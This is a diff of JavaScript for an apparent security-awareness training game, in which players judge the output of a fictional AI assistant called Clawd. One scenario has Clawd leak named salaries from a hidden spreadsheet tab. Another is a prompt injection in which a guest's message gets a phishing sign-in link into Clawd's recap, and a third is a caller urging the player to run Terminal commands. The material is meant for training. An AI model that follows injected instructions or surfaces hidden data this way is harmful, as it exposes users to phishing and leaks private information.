@@ -93,9 +93,8 @@ $("#setupGo").addEventListener("click", ()=>{
   const grants={};
   $$("#setupOpts .switch").forEach(s=> grants[s.dataset.setup]=s.classList.contains("on"));
   G.connectors = {drive:!!grants.drive, mail:!!grants.mail, cal:!!grants.cal};
-  const st=G.items["s_setup"];
-  if(st){
-    st.status="resolved";
+  const st={};
+  {
     const deep=(grants.files && (grants.f_kc||grants.f_ssh)) || grants.imp;
     const wide=grants.acc||grants.scr;
     st.res = (deep||wide)
@@ -106,6 +105,7 @@ $("#setupGo").addEventListener("click", ()=>{
            note:"Nothing dangerous was left on, and nothing useful either: Clawd could not read Drive, so the day's work stalled. Least privilege means the least that still does the job. The ones that mattered were Keychains and .ssh under Files and Folders, and “Help Improve Clawd”."}
         : {label:"Switched off Keychains, .ssh and chat sharing", verdict:"pass", points:5,
            note:"You clicked through “and 2 more”, found your password store and your keys, switched them off, and also turned off “Help Improve Clawd”, which would have shared client files with the vendor, while leaving Drive, mail, calendar and Slaack working. That is the whole skill: read the defaults all the way down, then keep what the job needs."});
+    G.setupRes=st.res;
   }
   beginDay();
 });
@@ -164,12 +164,34 @@ function clawdRoute(text, att){
   if(/(pricing|northstar said|recap)/.test(t) && live("q_reauth")){ runAI("q_reauth"); return; }
   if(/(sow|cover note|billing)/.test(t) && live("p_project")){ runAI("p_project"); return; }
   if(/(memory|remember)/.test(t)){ openMemory(); return; }
-  if(/(hidden|scrub|remove|clean|redact)/.test(t) && live("s_share")){ scrubSummary(); return; }
+  if(G.sumText && !att){
+    const about=/(hidden|comp_?2026|comp sheet|payroll|salar|okafor|point (4|four)|fourth|4th|sheets?|source|tab)/.test(t);
+    if(/(remove|without|drop|redo|exclude|scrub|redact|take out|delete|clean|rewrite|leave out|strip|only (the )?visible)/.test(t) && (about || /(it|that|them|summary|points?)/.test(t))){ scrubSummary(text); return; }
+    if(about || /(where|which|what).*(from|read|use)/.test(t)){ explainSummary(text); return; }
+  }
   aiUser(esc(text));
   if(/(financ|analy|brief|summar|draft)/.test(t)){ aiBot("That one's already done — it's further up in this chat. Tell me what you'd like changed and I'll redo it."); return; }
   aiBot(CLAWD_SMALLTALK[Math.floor(Math.random()*CLAWD_SMALLTALK.length)]);
 }
-function scrubSummary(){
+const SUM_PTS=["Volume: at 38 launches SpaceY is 2 short of tier T3. Its T2 rate (5.1%) sits 0.4 pts above market (4.7%).",
+  "Exclusivity (§14) lapses in June 2027. Renewal is NorthStar's pressure point, not SpaceY's.",
+  "Logistics pass-through doubled to $18.9M with no contract basis. §17 caps it at cost + 4%.",
+  "Room to give: launch-ops payroll is $6.8M across 37 staff (top earner R. Okafor, VP Launch Ops, $412k base). Trimming two roles funds a 0.3 pt concession."];
+function sumHtml(clean){
+  const pts=clean? SUM_PTS.slice(0,3) : SUM_PTS;
+  const sheets=Object.keys(XL_DATA).concat(["Assumptions","FX"]).concat(clean?[]:["Comp_2026"]);
+  G.sumText="Leverage points for the NorthStar negotiation: "+pts.map((p,i)=>(i+1)+". "+p).join(" ");
+  return "<b>Leverage points for the NorthStar negotiation</b><br>"+pts.map((p,i)=>(i+1)+". "+p).join("<br>")+
+    `<br><details class="cl-read"><summary>Read ${sheets.length} sheets</summary>${sheets.map(x=>"<span>"+x+"</span>").join("")}</details>`+
+    `<button class="ans-copy" data-copy="${esc(G.sumText)}">⧉ Copy</button>`;
+}
+function explainSummary(text){
+  aiUser(esc(text));
+  { const a=G.items["s_share"], b=G.items["a2_spray"]; if(a) a.inspected=true; if(b) b.inspected=true; }
+  if(G.summaryClean){ aiBot("Every figure in the current version comes from the Summary, Volume and Terms tabs."); return; }
+  aiBot("Points 1 to 3 come from the Summary, Volume and Terms tabs. Point 4 comes from <span class='mono'>Comp_2026</span>: 37 rows of name, title, base, bonus and equity. That sheet is hidden in the workbook, but I read every sheet in a file I'm given.");
+}
+function scrubSummary(text){ if(text){ aiUser(esc(text)); feed(nowStr(),"summary.rewrite exclude=Comp_2026","",true); G.summaryClean=true; aiBot("Done. Here it is without the compensation sheet.<br><br>"+sumHtml(true)); return; }
   aiUser("Remove anything sourced from hidden sheets in that summary.");
   feed(nowStr(),"summary.rewrite exclude=hidden_sheets","",true);
   aiBot("Done. I removed the two figures that came from the hidden sheet <span class='mono'>Comp_2026</span> (named salaries, 37 rows) and regenerated the summary from the visible tabs only. The clean version is ready to share.");
@@ -314,6 +336,7 @@ function beginDay(){
   const sched = items.filter(it=>!["endgate","setup","app"].includes(it.surface) && !it.followup);
   const delayOf = it => (RM||FAST) ? 400+sched.indexOf(it)*1000 : it.delay;
   items.forEach(it=>{ G.items[it.id] = {item:it, status:"pending", res:null}; });
+  if(G.setupRes && G.items["s_setup"]){ G.items["s_setup"].status="resolved"; G.items["s_setup"].res=G.setupRes; }
   const allIn=()=>{ G.allSpawned=true; $("#endDay").disabled=false; toast("☀️","That's everything for today. <b>End my day</b> when you're ready.","good"); };
   G.advance=null; G.head=null;
   if(RM||FAST){
@@ -345,7 +368,7 @@ function beginDay(){
   G.hints=0; { const hl=$("#hintLeft"); if(hl) hl.textContent=3; }
   G.cmdStage=null; G.clawdInstalled=false; G.driveLinked=false; $$('.perm-pop').forEach(x=>x.remove());
   G.docClean=false; G.triaging=false; G.pjFiles=null; G.bxState=null;
-  G.clip=null; G.cleanCopy=false; G.summaryClean=false; G.memory=null; G.memClean=false; G.zapOff=false; G.sspListed=false; G._updShown=false; G.reloginPending=false;
+  Object.keys(IR).forEach(k2=>delete IR[k2]); G.cmdStage=null; G.clip=null; G.cleanCopy=false; G.summaryClean=false; G.memory=null; G.memClean=false; G.zapOff=false; G.sspListed=false; G._updShown=false; G.reloginPending=false;
   renderChannels();
   updateStreakUI();
   setTimeout(()=>startTour(false), 600);
@@ -360,7 +383,7 @@ function renderClock(){
 }
 function abandonLevel(){
   clearInterval(clockTimer); clearInterval(officeTimer); clearInterval(clockTimer2);
-  if(G){ G.spawnTimers.forEach(clearTimeout); if(G.extMirror) clearInterval(G.extMirror);
+  if(G){ hudClose(); G.spawnTimers.forEach(clearTimeout); if(G.extMirror) clearInterval(G.extMirror);
     clearInterval(G.heartbeat); }
 }
 
@@ -595,60 +618,68 @@ async function runWebclip(itemId){
 }
 
 /* ---------------- Slaack composer ---------------- */
+function liveIn(ch){ return Object.values(G.items).reverse().find(x=>x.status==="live" && x.item.surface==="chat" && dmKey(x.item.channel||"#space-y",{from:x.item.from})===ch); }
+const NOT_IT={
+  q_reauth:["I can't open a file between meetings. Two lines: what did NorthStar say on pricing?","Still a file. I asked what NorthStar said about pricing last week."],
+  s_share:["That's not quite it. I need the leverage points themselves in here, nobody opens a file five minutes before a call.","Just the points, as text, please."],
+  l_link:["Hm, that's not it. I'm after the analysis Clawd did on the financials.","Not that one either. The leverage analysis?"],
+  a2_spray:["I've got that file already 😄 It's the leverage points I'm after.","Still need the leverage points, not a file."],
+  d_doc:["That isn't the one-pager, is it? Elan's team needs the NorthStar summary.","Not that one. The NorthStar one-page summary, please."]};
+function postFile(nm){
+  const ch=G.activeChan||"#space-y"; pushChat(ch,{from:"me", html:fileIcon(nm)+" <b>"+esc(nm)+"</b>"});
+  let lv=liveIn(ch); const ks=G.items["k_skill"], dd=G.items["d_doc"];
+  let id=lv? lv.item.id : (((ks&&ks.status==="live")||(dd&&dd.status==="live")) && ch==="#space-y" ? "d_doc" : null);
+  const who=lv? lv.item.from : (ch.startsWith("dm:")? ch.slice(3) : "priya");
+  if(/summary_DE/.test(nm)){ setTimeout(()=>typingThenPush(ch,{from:who, html:"Got it, thank you. Sending it on to Elan's team now."}),1100); return; }
+  const pool=NOT_IT[id]; G._notIt=G._notIt||{};
+  const line=pool? pool[Math.min((G._notIt[id]=(G._notIt[id]||0)+1)-1, pool.length-1)] : "Thanks, though I don't think I asked for that one?";
+  if(PEOPLE[who]) setTimeout(()=>typingThenPush(ch,{from:who, html:line}),1100);
+}
+document.addEventListener("copy", ()=>{ if(G) G.clipFresh=false; });
+document.addEventListener("click", e=>{ const cb=e.target.closest(".codeblock"); if(!cb||!G) return; const tx=cb.textContent; G.clip=tx; G.clipFresh=true;
+  try{ navigator.clipboard.writeText(tx).catch(()=>{}); }catch(_){} cb.classList.add("copied"); setTimeout(()=>cb.classList.remove("copied"),1200); });
 function wireSlack(){
   const at=$("#slackAttach"), inp=$("#slackInput"), snd=$("#slackSend");
   if(!at || at._wired) return; at._wired=true;
   at.addEventListener("click", ()=>{
-    const row=(k,name,meta)=>`<button class="fp-row" data-sl="${k}">${fileIcon(name)}<span class="fp-n"><b>${name}</b><span>${meta}</span></span></button>`;
-    const ss=G.items["s_share"], ll0=G.items["l_link"], ssLive=(ss&&ss.status==="live")||(ll0&&ll0.status==="live");
+    const row=(k,name,who,when)=>`<button class="fp-row" data-sl="${k}" data-name="${esc(name.toLowerCase())}">${fileIcon(name)}<span class="fp-n"><b>${esc(name)}</b><span>${who}</span></span><span class="fp-when">${when}</span></button>`;
+    const ch0=G.activeChan||"#space-y", chName=ch0.startsWith("dm:")? ((PEOPLE[ch0.slice(3)]||{}).name||"DM") : ch0;
+    const dfiles=G.drive.flatMap(f=>f.files.map(x=>Object.assign({folder:f.name},x))).filter(x=>!/Kickoff_SpaceY|^SpaceY_financials\.xlsx$/.test(x.name)).sort((a,b)=>(b.meta==="just now")-(a.meta==="just now")).slice(0,12);
     modal(`<div class="fp">
-      <div class="fp-h">Add a file to ${esc(G.activeChan||"#space-y")}<button class="fp-x" data-close>✕</button></div>
-      <div class="fp-search">🔍 <span>Search recent files</span></div>
-      <div class="fp-label">Recent</div>
-      ${ssLive? row("sum","Clawd_summary.md","You · a few minutes ago · Markdown"):""}
-      ${row("deck","Kickoff_SpaceY.pptx","You · yesterday · Presentation")}
-      ${row("fin","SpaceY_financials.xlsx","Elan Tusk · Dec 16 · Spreadsheet")}
-      ${row("zip","holiday_photos.zip","You · Dec 2 · Zip")}
-      <div class="fp-label">From Doogle Drive</div>
-      <div style="max-height:180px;overflow:auto">${G.drive.flatMap(f=>f.files).filter(x=>!/Kickoff_SpaceY|^SpaceY_financials\.xlsx$/.test(x.name)).sort((a,b)=>(b.meta==="just now")-(a.meta==="just now")).slice(0,10).map(x=>`<button class="fp-row" data-sl="file:${esc(x.name)}">${fileIcon(x.name)}<span class="fp-n"><b>${esc(x.name)}</b><span>Doogle Drive · ${esc(x.meta||"")}</span></span></button>`).join("")}</div>
-      <div class="fp-foot"><span>💻 Upload from your computer</span><span>Doogle Drive</span></div></div>`);
+      <div class="fp-h"><span>Add a file<small>to ${esc(chName)}</small></span><button class="fp-x" data-close>✕</button></div>
+      <label class="fp-search"><span>⌕</span><input id="fpQ" placeholder="Search files" autocomplete="off"></label>
+      <div class="fp-tabs"><button class="on" data-fpt="all">All</button><button data-fpt="recent">Recent</button><button data-fpt="drive">Doogle Drive</button></div>
+      <div class="fp-list" id="fpList">
+        <div data-grp="recent"><div class="fp-label">Recent</div>
+          ${row("deck","Kickoff_SpaceY.pptx","You","Yesterday")}
+          ${row("fin","SpaceY_financials.xlsx","Elan Tusk","Dec 17")}
+          ${row("zip","holiday_photos.zip","You","Dec 2")}</div>
+        <div data-grp="drive"><div class="fp-label">Doogle Drive</div>
+          ${dfiles.map(x=>row("file:"+esc(x.name), x.name, esc(x.folder||"My Drive"), esc(/just now/.test(x.meta||"")?"Just now":((x.meta||"").split("·")[0].trim()||"Dec 18")))).join("")}</div>
+        <div class="fp-none" id="fpNone" hidden>No files match.</div>
+      </div>
+      <div class="fp-foot"><button id="fpUp">Upload from your computer</button><span>Select a file to add it to the message</span></div></div>`);
+    { let tabK="all"; const filt=()=>{ const q=($("#fpQ").value||"").trim().toLowerCase(); let n=0;
+        $$("#fpList [data-grp]").forEach(gp=>{ let m=0; gp.querySelectorAll(".fp-row").forEach(r=>{ const ok=(tabK==="all"||tabK===gp.dataset.grp) && (!q || r.dataset.name.includes(q)); r.hidden=!ok; if(ok) m++; }); gp.hidden=!m; n+=m; });
+        $("#fpNone").hidden=!!n; };
+      $("#fpQ").addEventListener("input", filt); $("#fpQ").focus();
+      $$("#modal-root [data-fpt]").forEach(tb=>tb.addEventListener("click", ()=>{ tabK=tb.dataset.fpt; $$("#modal-root [data-fpt]").forEach(x=>x.classList.toggle("on",x===tb)); filt(); }));
+      $("#fpUp").addEventListener("click", ()=>toast("💻","Nothing in Finder needs uploading right now.","")); }
     $$("#modal-root [data-sl]").forEach(b=> b.addEventListener("click", ()=>{
       const k=b.dataset.sl; closeModal();
       const st=G.items["s_kickoff"];
-      if(k==="deck"){
+      if(k==="deck" && !(st && st.status==="live")){ postFile("Kickoff_SpaceY.pptx"); }
+      else if(k==="deck"){
         pushChat(G.activeChan||"#space-y",{from:"me", html:"📙 <b>Kickoff_SpaceY.pptx</b>"});
         if(st && st.status==="live") resolveItem("s_kickoff",{verdict:"pass",points:10,label:"Posted the kickoff deck",
           note:"The deck, in the channel, as planned — an internal file for an audience that was supposed to see it.",
           reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
       } else if(k==="fin"){
-        pushChat(G.activeChan||"#space-y",{from:"me", html:"📊 <b>SpaceY_financials.xlsx</b>"});
-        if(st && st.status==="live") resolveItem("s_kickoff",{verdict:"fail",points:0,label:"Posted the client financials instead",
+        if(st && st.status==="live"){ pushChat(G.activeChan||"#space-y",{from:"me", html:"📊 <b>SpaceY_financials.xlsx</b>"}); resolveItem("s_kickoff",{verdict:"fail",points:0,label:"Posted the client financials instead",
           note:"Wrong file. #space-y has three client-side guests — the client's confidential negotiation numbers just went in front of all of them, one picker row below the deck. Audience is part of every upload decision.",
-          reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
-        else toast("😬","That file is marked Confidential · client.","bad");
-      } else if(k.startsWith("file:")){
-        const nm=k.slice(5), ch=G.activeChan||"#space-y";
-        pushChat(ch,{from:"me", html:"📄 <b>"+esc(nm)+"</b>"});
-        { const ll=G.items["l_link"]; if(ch==="dm:priya" && ll && ll.status==="live") resolveItem("l_link",{verdict:"pass",points:15,label:"Sent Priya the file instead of a public link",
-            note:"The only way to share the chat was a link anyone could open. You kept it private and gave Priya what she actually needed, in a DM."}); }
-        const who=ch.startsWith("dm:")? ch.slice(3) : "priya";
-        setTimeout(()=>typingThenPush(ch,{from:who, html:/summary_DE/.test(nm)? "Got it, thank you. Sending it on to Elan's team now." : "Thanks!"}), 1100);
-      } else if((k==="sum"||k==="sumclean") && (G.activeChan||"")==="dm:priya" && G.items["l_link"] && G.items["l_link"].status==="live"){
-        pushChat("dm:priya",{from:"me", html:"📄 <b>Clawd_summary.md</b>"});
-        resolveItem("l_link",{verdict:"pass",points:15,label:"Sent Priya the summary instead of a public link",
-          note:"The only way to share the chat was a link anyone could open. You kept it private and gave Priya what she actually needed, in a DM."});
-        setTimeout(()=>typingThenPush("dm:priya",{from:"priya", html:"Thanks!"}),1100);
-      } else if(k==="sum" || k==="sumclean"){
-        const ss=G.items["s_share"];
-        pushChat(G.activeChan||"#space-y",{from:"me", html:"📄 <b>Clawd_summary.md</b>"});
-        if(ss && ss.status==="live"){
-          if(G.summaryClean) resolveItem("s_share",{verdict:"pass",points:20,label:"Scrubbed the hidden-sheet data, then shared",
-            note:"You caught the one grey line under Clawd's answer, asked what the summary was built from, and shared the version made from visible tabs only. The deal team got the leverage points; the salaries stayed in a sheet nobody was meant to see.",
-            reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
-          else resolveItem("s_share",{verdict:"fail",points:0,label:"Shared the raw AI summary",
-            note:"The summary cited two figures from a hidden sheet — named salaries for 37 SpaceY employees — and it went into a channel with the counterparty's liaison in it. You never opened that sheet. Clawd did, said so in one grey line, and its output carried the data out the door.",
-            reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
-        }
+          reply:{from:"priya",channel:"#space-y",text:"thanks!"}}); }
+        else postFile("SpaceY_financials.xlsx");
+      } else if(k.startsWith("file:")){ postFile(k.slice(5));
       } else {
         toast("🏖️","holiday_photos.zip stays between you and your memories.","");
       }
@@ -657,11 +688,41 @@ function wireSlack(){
   const send=()=>{ const v=inp.value.trim(); if(!v) return; inp.value="";
     const ch=G.activeChan||"#space-y"; pushChat(ch,{from:"me", html:esc(v)});
     const who = ch.startsWith("dm:")? ch.slice(3) : (ch==="#random"? ["marcus","jules","priya"][Math.floor(Math.random()*3)] : ((Object.values(G.items).reverse().find(x=>x.status==="live" && x.item.surface==="chat" && dmKey(x.item.channel||"#space-y",{from:x.item.from})===ch)||{item:{from:"priya"}}).item.from));
+    if(ch==="dm:dana" && irHear(v)) return;
     const t=v.toLowerCase(); let pool;
+    { const lv=liveIn(ch), id=lv&&lv.item.id, on=k=>G.items[k]&&G.items[k].status==="live", say=(w,x)=>setTimeout(()=>typingThenPush(ch,{from:w, html:x}),1000);
+      const pts=v.length>60 && /(leverage|\bt[23]\b|exclusiv|pass-through|§14|launches|payroll)/.test(t);
+      if(on("s_share") && ch==="#space-y" && (pts || id==="s_share")){
+        if(pts){ const leak=/(payroll|okafor|412k|37 staff|comp_?2026|salar)/.test(t);
+          if(leak) resolveItem("s_share",{verdict:"fail",points:0,label:"Pasted Clawd's answer as written",
+            note:"Point 4 quoted SpaceY's launch-ops payroll and named its top earner with his base pay. That came from Comp_2026, a hidden sheet in the workbook. You never opened it; Clawd did, and listed it in the “Read sheets” line under its answer. #space-y has guests from SpaceY in it, and they have now read a colleague's salary.",
+            reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
+          else resolveItem("s_share",{verdict:"pass",points:20,label:"Posted the points without the payroll line",
+            note:"Three points traced to tabs you could see. The fourth quoted named pay from Comp_2026, a hidden sheet, and you kept it out of a channel with the client's own people in it.",
+            reply:{from:"priya",channel:"#space-y",text:"thanks!"}});
+          return; }
+        if(v.length>24){ say("priya","Could you paste the actual points in here? They won't have Clawd open."); return; } }
+      if(on("l_link") && ch==="dm:priya" && (pts || id==="l_link")){
+        if(/clawd\.ai\/share/.test(t)){ /* handled by the share dialog */ }
+        else if(pts){ resolveItem("l_link",{verdict:"pass",points:15,label:"Pasted the analysis instead of a public link",
+            note:"The only way to share the chat was a link anyone could open. You kept it private and gave Priya what she actually needed, in a DM."});
+          say("priya","Perfect, that's all I needed."); return; }
+        else if(v.length>24){ say("priya","I meant the analysis itself, whatever's easiest."); return; } }
+      if(on("q_reauth") && ch==="dm:tyler"){
+        if(v.length>40 && /(\bt2\b|cap|pass-through|volume|cost ?\+ ?4|rate)/.test(t)){
+          if(/(slaack-auth|re-?authenticate)/.test(t)) resolveItem("q_reauth",{verdict:"partial",points:8,label:"Sent Tyler the recap with the sign-in line still in it",
+            note:"You never clicked it, but you passed it on: the last line of Clawd's answer, with a link to slaack-auth.co, is now in the CEO's DMs under your name. That line came from a guest's message written for the assistant, and the Sources line did not account for it.",
+            reply:{from:"tyler",channel:"dm",text:"Thanks."}});
+          else resolveItem("q_reauth",{verdict:"pass",points:20,label:"Sent the recap, left the link out",
+            note:"You took the two lines that answered the question and dropped the sign-in link that had no business being in a recap. It pointed at slaack-auth.co, and Clawd's Sources line did not account for it.",
+            reply:{from:"tyler",channel:"dm",text:"Thanks."}});
+          return; }
+        if(v.length>12 && !/\?\s*$/.test(t)){ say("tyler","That's not what I asked. NorthStar, pricing, last week. Two lines."); return; } }
+    }
     if(/\?\s*$/.test(t)) pool=["Good question. Use your judgment, I trust you on it.","Not sure off the top of my head. Whatever gets it done properly.","I'd have to check. Go with what you think is right."];
-    else if(/(done|sent|here|attached|posted|finished)/.test(t)) pool=["Great, thanks!","Got it, thank you.","Perfect. Appreciate it."];
-    else if(/(hi|hey|hello|morning|yo)\b/.test(t)) pool=["Hey! Busy one today.","Morning! How's it going?","Hey hey."];
-    else if(/(thanks|thank you|ty|cheers)/.test(t)) pool=["Anytime.","No worries!","👍"];
+    else if(/\b(done|sent|attached|posted|finished)\b/.test(t) && v.length<60) pool=["Great, thanks!","Got it, thank you.","Perfect. Appreciate it."];
+    else if(/^(hi|hey|hello|morning|yo)\b/.test(t)) pool=["Hey! Busy one today.","Morning! How's it going?","Hey hey."];
+    else if(/\b(thanks|thank you|ty|cheers)\b/.test(t) && v.length<40) pool=["Anytime.","No worries!","👍"];
     else if(ch==="#random") pool=["😂","this channel remains undefeated","I'm putting that on a mug"];
     else pool=["Okay, keep me posted.","Sounds good.","👍 shout if you get stuck.","Noted, thanks."];
     if(who==="dana") pool = G.clip
@@ -716,8 +777,9 @@ function openMail(id){
   $("#gmxMain").classList.add("reading");
   if(!it){
     const p = PEOPLE[m.info.person]||PEOPLE.system;
-    box.innerHTML = mailHead(p, m.info.fromLine, m.info.subject, m.date, false)+`<div class="mr-body">${m.info.body}</div>
+    box.innerHTML = mailHead(p, m.info.fromLine, m.info.subject, m.date, false)+`<div class="mr-body">${m.info.body}</div>${m.info.attach? `<div class="mr-attach" id="infoAtt" style="cursor:pointer">${fileIcon(m.info.attach)} ${esc(m.info.attach)} <span style="color:var(--faint);font-size:11px">· 284 KB</span></div>`:""}
       <div class="gr-pills"><button id="infoReply">↩ Reply</button><button>↪ Forward</button></div>`;
+    { const ia=$("#infoAtt"); if(ia) ia.addEventListener("click", ()=>openFile(m.info.attach)); }
     { const ir=$("#infoReply"); if(ir) ir.addEventListener("click", ()=>{
         const tgt=m.info.replyItem && G.mails.find(x=>x.item && x.item.id===m.info.replyItem);
         if(tgt && G.items[m.info.replyItem].status==="live"){ openMail(tgt.id); const rb=$("#mrReply"); if(rb) rb.click(); }
@@ -740,7 +802,7 @@ function openMail(id){
       <div class="grc-body" contenteditable="true" spellcheck="false">Hi ${esc(p.name.split(" ")[0])},<br><br>${it.attachHint? "No problem — resending the financials deck here. Shout if it doesn't open." : "Thanks — got it."}<br><br>Best,<br>${esc(meName)}</div>
       <div class="grc-quote">•••</div>
       <div id="mrChip" class="grc-att"></div>
-      <div class="grc-bar"><button class="grc-send" id="mrSend">Send <i>▾</i></button><span>A</span><button id="mrAttach" title="Attach files">📎</button><span>🔗</span><span>😊</span><span>🖼</span><span class="grc-trash" id="mrDiscard">🗑</span></div>
+      <div class="grc-bar"><button class="grc-send" id="mrSend"><span>Send</span><i><svg width="10" height="6" viewBox="0 0 10 6"><path d="M0 0l5 6 5-6z" fill="currentColor"/></svg></i></button><span>A</span><button id="mrAttach" title="Attach files">📎</button><span>🔗</span><span>😊</span><span>🖼</span><span class="grc-trash" id="mrDiscard">🗑</span></div>
     </div>` : "";
   const moreBtn = it.noButtons? `<span class="gr-morewrap"><button class="gr-i" id="mrMore">⋮</button><div id="mrMenu" style="display:none" class="msg-menu static gr-menu"><button data-mmclose>Reply</button><button data-mmclose>Forward</button><button data-mmclose>Filter messages like this</button><button data-mmclose>Block “${esc(p.name)}”</button><button data-mmclose>Report spam</button><button data-report="${it.id}">Report phishing</button><button data-mmclose>Mark as unread</button></div></span>` : "";
   box.innerHTML =
@@ -909,14 +971,15 @@ function spraySideshow(){
 }
 async function flowSpray(st){
   const it = st.item;
-  aiUser("Analyze <b>SpaceY_financials.xlsx</b> — leverage points for the partner negotiation.");
+  { const la=G.lastAsk||{}; const fn=la.att||"SpaceY_financials.xlsx";
+    aiUser(`<span class="grc-file">${fileIcon(fn)}<b>${esc(fn)}</b></span><br>`+esc(la.text||"Leverage points for the NorthStar negotiation, please.")); }
   if(!G.connectors.drive){ aiBot("Doogle Drive is switched off under Connectors — turn it on and I'll read the workbook."); return; }
   const clean=!!G.cleanCopy;
-  feed(nowStr(), clean? "drive.read SpaceY_financials (visible sheets).xlsx (11 sheets)" : "drive.read SpaceY_financials.xlsx (12 sheets, 1 hidden)","",true);
+  { const n=Object.keys(XL_DATA).length+2; feed(nowStr(), clean? "drive.read SpaceY_financials (visible sheets).xlsx ("+n+" sheets)" : "drive.read SpaceY_financials.xlsx ("+(n+1)+" sheets)","",true); }
   await sleep(1100);
   feed(nowStr(),"analyze margins · terms · volume breaks","",true);
   await sleep(1000);
-  aiBot("<b>Negotiation read — three points of leverage:</b><br>1. NorthStar's volume tiers lag market by ~4% at SpaceY's scale.<br>2. Exclusivity (§14) expires Q2 — renewal is their pressure point, not yours.<br>3. Logistics pass-through doubled YoY with no contract basis; comp-adjusted, that's the claw-back.<br>"+(clean? "" : "<span class='mono' style='color:var(--faint);font-size:10.5px'>ⓘ 2 figures sourced from hidden sheet “Comp_2026”</span>"));
+  aiBot(sumHtml(clean));
   if(clean) G.summaryClean=true;
   feed(nowStr(),"done","",true);
   resolveItem(it.id, {verdict:"pass", points:20, label:"Ran the analysis in the workspace-plan Clawd",
@@ -968,7 +1031,6 @@ function renderChips(){
     const it = st.item;
     if(it.id==="t1_summary") add("Summarize DE_onboarding.pdf", ()=>runAI(it.id));
     if(it.special==="envPaste") add("Debug Marcus's error", ()=>runAI(it.id));
-    if(it.special==="sprayRun") add("Analyze SpaceY_financials.xlsx", ()=>runAI(it.id));
     if(it.special==="injectionRun") add("Summarize SpaceY_brief_v2.pdf", ()=>runAI(it.id));
     if(it.special==="dayPrep") add("Prep my morning", ()=>runAI(it.id));
     if(it.special==="memoryRun") add("Summarize SpaceY_brief_v2.pdf", ()=>runAI(it.id));
@@ -1293,24 +1355,151 @@ function openScript(){
 }
 document.addEventListener("click", e=>{ if(e.target.closest("[data-script]")) openScript(); });
 function postCmd(i, who){
-  G.cmdStage=i; G.clip=IR_CMDS[i][0];
+  G.cmdStage=i; G.clip=IR_CMDS[i][0]; G.clipFresh=true;
   typingThenPush("dm",{from:who||"dana", html:IR_CMDS[i][1]+(i===2? "<span class='filecard' data-script='1'><span class='fic f-doc'></span><span><b>edge_diag.sh</b><small>Shell script · 4 KB</small></span></span>":"")+"<span class='codeblock'>"+esc(G.clip)+"</span>"});
   const dt=$("#dockTerm"); if(dt) dt.classList.add("ping");
 }
-function dropCommand(it){
-  if(G.cmdStage!=null) return;
-  postCmd(0, it.from);
+/* ---------------- the incident: one engine, spoken in the huddle or typed in the DM ---------------- */
+const IR={};
+function hudRoot(){ let r=$("#hud-root"); if(!r){ r=document.createElement("div"); r.id="hud-root"; document.body.appendChild(r); } return r; }
+function notify(who, where, text, chan){
+  const p=PEOPLE[who]||PEOPLE.system;
+  toast(`<span class="nt-av" style="background:${p.color}">${p.photo? `<img src="${esc(p.photo)}" alt="">` : p.initials}</span>`,
+    `<small>Slaack · ${esc(where)}</small><b>${esc(p.name)}</b><span class="nt-tx">${esc(text)}</span>`, "note",
+    ()=>{ selectPane("chat"); G.activeChan=chan; renderChannels(); renderMsgs(); });
+}
+function hudClose(){ const hd=G&&G.hud; if(hd){ if(hd.rec){ const r=hd.rec; hd.rec=null; try{ r.stop(); }catch(_){} } clearInterval(hd.tick); } if(G) G.hud=null; ringStop(); const r=$("#hud-root"); if(r) r.innerHTML=""; document.body.classList.remove("sharing"); }
+function hudMin(on){ const el=$("#hud"); if(el){ el.classList.toggle("min", on); if(G.hud) G.hud.min=on; if(!on){ const cp=$("#hdCap"); if(cp) cp.scrollTop=cp.scrollHeight; } } }
+function hudLine(who, txt){
+  const cap=$("#hdCap"); if(!cap||!G.hud) return; const first=PEOPLE[G.hud.it.from].name.split(" ")[0];
+  const d=document.createElement("div"); d.className="hd-line"+(who==="you"?" you":who==="sys"?" sys":"");
+  d.innerHTML = who==="sys"? esc(txt) : `<b>${who==="you"?"You":esc(first)}</b> ${esc(txt)}`; cap.appendChild(d); cap.scrollTop=cap.scrollHeight;
+  if(who==="v"){ const m=$("#hmCap"); if(m) m.textContent=txt; const mini=$("#hudMini"); if(mini && G.hud.min){ mini.classList.remove("nudge"); void mini.offsetWidth; mini.classList.add("nudge"); } }
+}
+function vSay(txt, cb){
+  const cap=$("#hdCap"); if(!cap||!G.hud){ if(cb) cb(); return; } const hd=G.hud, first=PEOPLE[hd.it.from].name.split(" ")[0];
+  const d=document.createElement("div"); d.className="hd-line typing"; d.innerHTML=`<b>${esc(first)}</b> …`; cap.appendChild(d); cap.scrollTop=cap.scrollHeight;
+  $$("#hud .sp-v").forEach(x=>x.classList.add("speaking"));
+  setTimeout(()=>{ if(G.hud!==hd) return; d.remove(); hudLine("v", txt); setTimeout(()=>{ if(G.hud===hd) $$("#hud .sp-v").forEach(x=>x.classList.remove("speaking")); }, 1800); if(cb) cb(); }, RM?50:1300);
+}
+function irSay(txt, cb){ const it=IR.it; if(G.hud) vSay(txt, cb); else { if(it) typingThenPush("dm",{from:it.from, html:esc(txt)}); if(cb) cb(); } }
+const IR_SPOKEN=["Right. While the team digs, a quick sanity check on your machine. I've put a command in our DM. Run it in Terminal and tell me what it prints, or share your screen and I'll watch.",
+  "Next one's in the DM. Same drill.",
+  "Last step. I've dropped our standard diagnostics script in the DM. Save it and run it, it takes about two minutes."];
+function irCmd(i){ const it=IR.it; if(!it) return; const st=G.items[it.id]; if(!st||st.status!=="live") return;
+  postCmd(i, it.from); if(G.hud){ vSay(IR_SPOKEN[i]); notify(it.from,"Direct message", i===2? "edge_diag.sh" : IR_CMDS[i][0], "dm:"+it.from); } }
+function irAdvance(s, ack){ if(G.cmdStage!==s) return; G.cmdStage=s+0.5; clearTimeout(IR.nag); irSay(ack); setTimeout(()=>irCmd(s+1), RM?150:2600); }
+function irHear(txt){
+  const st=G.items["v_call"]; if(!st||st.status!=="live") return false;
+  if(/\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ handleAction("v_call","verify"); return true; }
+  if(!IR.on) return false;
+  const s=G.cmdStage, t=txt.trim();
+  if(s===0||s===1){
+    const ok = s===0? (/^["'`]?you["'`]?[.!]?$/i.test(t) || /(print|say|said|got|output|return|result|show|gave|came)\w*\W+(back\W+)?(is\W+|was\W+|me\W+)?["'`]?you\b/i.test(t) || /you@edge/i.test(t))
+                    : /10\.44|utun|inet|\b118\b/i.test(t);
